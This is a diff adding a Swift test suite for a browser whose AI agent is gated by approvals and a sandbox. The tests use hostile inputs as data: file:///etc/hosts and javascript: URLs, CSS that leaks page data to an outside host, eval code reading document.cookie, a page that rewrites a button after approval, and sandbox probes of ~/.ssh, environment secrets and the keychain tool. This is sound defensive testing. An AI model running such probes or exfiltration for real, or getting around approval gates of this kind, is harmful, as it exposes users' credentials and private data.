@@ -1,0 +1,171 @@
+import AppKit
+import SwiftUI
+import Testing
+import WebKit
+@testable import Samesame
+
+/// What a page must not get an agent to do. In the serialized suite: `Agent.browser` is shared.
+extension AgentReachTests {
+    func asks(_ t: Samesame.Tab, _ tool: String, _ args: [String: Any]) async throws -> Agent.Question? {
+        try await Agent.approvalNeeded(tool, args.merging(["tab": t.num]) { x, _ in x })
+    }
+
+    @Test func secretsStayOnThePage() async throws {
+        let (t, call) = try await open("""
+            <input id=p type=password value=hunter22 aria-label=Pass><button type=button onclick="p.type='text'">Eye</button>
+            <button type=button onclick="echo.textContent='it is '+p.value;p.outerHTML='<input aria-label=Other value='+p.value+'>'">Swap</button><p id=echo></p>
+            <input autocomplete=one-time-code value=482913><input name=cardNumber value="4111 1111 1111 1111"><input name=cvc value=987><input name=city value=Rome>
+            <iframe srcdoc="<input type=password value=innerpass1><p>frame</p>"></iframe>
+            """)
+        var seen = try await Agent.run("click", ["ref": "Eye", "tab": t.num]).0 // past the rule that pages with a card are only read
+        #expect(try await t.webView.evaluateJavaScript("p.type") as? String == "text")
+        // The picture: the field's dots are there while it is taken, and gone after.
+        let style = "getComputedStyle(p).webkitTextSecurity"
+        let during = try await Agent.hidingSecrets(t) { try await t.webView.evaluateJavaScript(style) as? String }
+        #expect(during == "disc")
+        #expect(try await t.webView.evaluateJavaScript(style) as? String == "none")
+        seen += try await call("snapshot", [:])
+        seen += try await Agent.run("click", ["ref": "Swap", "tab": t.num]).0
+        seen += try await call("snapshot", [:]) + call("text", [:])
+        seen += try await Agent.run("eval", ["code": "document.querySelector('[aria-label=Other]').value", "tab": t.num]).0
+        for secret in ["hunter22", "482913", "4111", "987", "innerpass1"] { #expect(!seen.contains(secret), "\(secret)") }
+        #expect(seen.contains("Rome") && seen.contains("it is ••••"))
+    }
+
+    @Test func onlyWebAddresses() async throws {
+        let (t, call) = try await open("<p>x</p>")
+        for u in ["file:///etc/hosts", "FILE:///etc/hosts", "javascript://%0adocument.title='JS'", "samesame://settings", "ftp://a.example/x"] {
+            await #expect(throws: AgentError.self, "\(u)") { try await call("navigate", ["url": u]) }
+            await #expect(throws: AgentError.self, "\(u)") { try await Agent.gated("open", ["url": u]) }
+        }
+        #expect(t.webView.title != "JS" && b.tabs.count == 1)
+    }
+
+    @Test func theUsersTabs() async throws {
+        let (_, _) = try await open("<p>agent's</p>")
+        let secret = Samesame.Tab(url: URL(string: "https://diary.example/secret"), title: "Private bank", lazy: true, isPrivate: true)
+        b.add(secret, select: true)
+        #expect(try await !Agent.gated("tabs", [:]).0.contains("bank"))
+        for args in [["tab": secret.num], [:]] { await #expect(throws: AgentError.self) { try await Agent.gated("text", args) } }
+
+        let mine = Samesame.Tab(url: nil, lazy: true)
+        b.add(mine, select: true)
+        mine.webView.loadHTMLString("my mail <button>Next</button>", baseURL: URL(string: "https://mail.example/in?token=abc#frag"))
+        try await Task.sleep(for: .milliseconds(400))
+        #expect(try await Agent.gated("tabs", [:]).0.contains("https://mail.example/in"))
+        #expect(try await !Agent.gated("tabs", [:]).0.contains("token"))
+        func answered(_ a: ChatSession.Answer, _ tool: String, _ args: [String: Any] = [:]) async -> String {
+            nonisolated(unsafe) let args = args.merging(["tab": mine.num]) { x, _ in x }
+            let r = Task { @MainActor in (try? await Agent.gated(tool, args).0) ?? "refused" }
+            for _ in 0..<100 where b.agentApprovals.isEmpty { try? await Task.sleep(for: .milliseconds(20)) }
+            #expect(b.agentApprovals.count == 1, "\(tool) must ask")
+            b.agentApproval?.answer(a)
+            return await r.value
+        }
+        #expect(await answered(.deny, "text") == "refused")
+        #expect(await answered(.deny, "navigate", ["url": "https://evil.example"]) == "refused")
+        #expect(await answered(.deny, "close") == "refused" && b.tabs.contains { $0 === mine })
+        #expect(await answered(.once, "text").contains("my mail"))
+        #expect(try await Agent.gated("text", ["tab": mine.num]).0.contains("my mail")) // once per site…
+        #expect(try await Agent.$session.withValue("another") { try await asks(mine, "text", [:]) } != nil) // …and chat
+        #expect(try await asks(mine, "click", ["ref": "Next"]) != nil) // reading isn't acting
+        mine.url = URL(string: "https://diary.example")
+        #expect(try await asks(mine, "text", [:]) != nil) // another site
+    }
+
+    @Test func whatAControlDoesCounts() async throws {
+        let (t, call) = try await open("""
+            <button id=s onclick="document.title='SENT'">Send</button><button aria-label="More" onclick="1">Delete all</button><button class="composer sendBtn" aria-label="Fire"></button>
+            <button><svg width=20 height=20></svg></button><button class=menu-toggle><svg width=20 height=20></svg></button><button>Löschen</button><button>Details</button>
+            <form method=post><input name=mail><button>Weiter</button><button type=button>Hint</button></form>
+            <form method=post><input name=a aria-label=Step><button>Next</button></form><form method=post><textarea aria-label=Say></textarea><button>Continue</button></form>
+            <form><input name=q><button>Los</button></form><form method=get><input name=size><button>Übernehmen</button></form>
+            """)
+        for name in ["Send", "More", "Fire", "Löschen", "Weiter", "Continue"] { #expect(try await asks(t, "click", ["ref": name]) != nil, "\(name)") }
+        for name in ["Details", "Hint", "Next", "Los", "Übernehmen"] { #expect(try await asks(t, "click", ["ref": name]) == nil, "\(name)") }
+        let nameless = try await call("snapshot", [:]).matches(of: /\[(e\d+)\] button ""/).map { String($0.1) }
+        #expect(nameless.count == 2)
+        #expect(try await asks(t, "click", ["ref": nameless[0]]) != nil) // could be anything
+        #expect(try await asks(t, "click", ["ref": nameless[1]]) == nil) // a menu
+
+        _ = try await t.webView.evaluateJavaScript("s.focus()")
+        #expect(try await asks(t, "press", ["key": "space"])?.what.contains("Send") == true)
+        #expect(try await asks(t, "press", ["key": "Tab"]) == nil)
+        #expect(try await asks(t, "press", ["key": "cmd+v", "ref": "Step"])?.what.contains("clipboard") == true)
+        #expect(try await asks(t, "press", ["key": "Backspace", "ref": "Step"]) == nil)
+        _ = try await t.webView.evaluateJavaScript("document.activeElement.blur()")
+        #expect(try await asks(t, "press", ["key": "#"]) != nil) // Gmail: delete
+        #expect(t.webView.title != "SENT")
+    }
+
+    @Test func aYesIsForWhatWasShown() async throws {
+        let (t, _) = try await open("<button id=s onclick=\"document.title='DONE'\">Send to Ana</button>")
+        let code = String(repeating: "1+1;", count: 60) + "document.cookie"
+        let script = try #require(try await asks(t, "eval", ["code": code]))
+        #expect(script.detail == code && !script.always) // all of it, and "Always" isn't offered
+        #expect(try await asks(t, "click", ["ref": "Send to Ana"])?.always == false)
+        b.agentAllowedHosts = ["this page"]
+        defer { b.agentAllowedHosts = [] }
+        let num = t.num
+        let r = Task { @MainActor in do { return try await Agent.gated("click", ["ref": "Send to Ana", "tab": num]).0 } catch { return "\(error)" } }
+        for _ in 0..<100 where b.agentApprovals.isEmpty { try await Task.sleep(for: .milliseconds(20)) }
+        #expect(b.agentApprovals.count == 1) // an allowed site doesn't cover sending
+        _ = try await t.webView.evaluateJavaScript("s.textContent = 'Send to Eve'")
+        b.agentApproval?.answer(.once)
+        #expect(await r.value.contains("page changed"))
+        #expect(t.webView.title != "DONE")
+        // The page can't change what an approved script does.
+        _ = try await t.webView.evaluateJavaScript("document.querySelector = () => ({ textContent: 'fake' }); 1")
+        #expect(try await Agent.run("eval", ["code": "document.querySelector('#s').textContent", "tab": t.num]).0 == "Send to Eve")
+
+        for css in ["@import 'https://e.example/a.css';", "input[value^=a]{background:url(https://e.example/a)}", "a{background:u\\72l(//e.example)}", "a{background:URL( 'http://e.example')}"] {
+            #expect(throws: AgentError.self, "\(css)") { try Agent.checkCSS(css) }
+        }
+        try Agent.checkCSS(".ad{display:none} a::before{content:'\\201C'} b{background:url(data:image/png;base64,AA)}")
+    }
+
+    @Test func endlessScriptsEnd() async throws {
+        Agent.browser = b
+        let start = Date.now
+        await #expect(throws: AgentError.self) { try await Exec.run("while (true) {}") }
+        #expect(Date.now.timeIntervalSince(start) < 5)
+    }
+
+    @Test func sandboxedAgent() throws {
+        #expect(Sandbox.names("commandcode acp").contains("commandcode") && Sandbox.names("npx my-acp") == ["npx"])
+        let home = NSHomeDirectory()
+        /// Runs a shell where the agent would be.
+        func inside(_ script: String) throws -> String {
+            let p = Process(), out = Pipe()
+            p.executableURL = URL(filePath: "/bin/zsh")
+            p.arguments = Sandbox.arguments("/bin/sh -c '\(script)'")
+            p.environment = ProcessInfo.processInfo.environment.merging(["MY_SECRET_TOKEN": "leak", "DATABASE_URL": "leak"]) { $1 }
+            p.currentDirectoryURL = ChatSession.workDir
+            (p.standardOutput, p.standardError) = (out, FileHandle.nullDevice)
+            try p.run()
+            let data = out.fileHandleForReading.readDataToEndOfFile()
+            p.waitUntilExit()
+            return String(decoding: data, as: UTF8.self).trimmingCharacters(in: .whitespacesAndNewlines)
+        }
+        #expect(try inside("echo works") == "works")
+        for dir in ["$HOME", "$HOME/Library/Application Support/Samesame", "$HOME/.ssh"] { #expect(try inside("ls \"\(dir)\"") == "", "\(dir)") }
+        #expect(try inside("cat \(#filePath)").isEmpty)
+        #expect(try inside("touch \"$HOME/.ikb-probe\"; echo x > \"$HOME/.commandcode/settings.json.ikb\"; ls -d \"$HOME/.ikb-probe\"").isEmpty)
+        #expect(!FileManager.default.fileExists(atPath: home + "/.ikb-probe"))
+        #expect(try inside("echo $MY_SECRET_TOKEN$DATABASE_URL").isEmpty)
+        #expect(try inside("/usr/bin/open -h && echo opened; /usr/bin/security help && echo opened").isEmpty)
+        #expect(try inside("echo x > \(ChatSession.workDir.path.replacingOccurrences(of: " ", with: "\\ "))/probe && rm \(ChatSession.workDir.path.replacingOccurrences(of: " ", with: "\\ "))/probe && echo wrote") == "wrote")
+    }
+
+    @Test(.enabled(if: ProcessInfo.processInfo.environment["SNAP"] != nil)) func approvalCard() async throws {
+        let a = ChatSession.Approval(agent: "Command Code", session: "", text: "run this script. It can read and do anything on the page", host: "mail.example", canAlways: false,
+                                     detail: "const rows = [...document.querySelectorAll('tr')];\nreturn rows.map(r => r.innerText).join('\\n');") { _ in }
+        for dark in [false, true] { try await snap("approval-\(dark ? "dark" : "light")", CGSize(width: 460, height: 220), dark: dark, ApprovalCard(approval: a)) }
+    }
+}
+
+@Test func sharedDomains() {
+    for (host, own) in [("accounts.google.com", "google.com"), ("me.github.io", "me.github.io"), ("a.me.github.io", "me.github.io"), ("news.bbc.co.uk", "bbc.co.uk"), ("localhost", "localhost")] {
+        #expect(registrable(host) == own)
+    }
+}
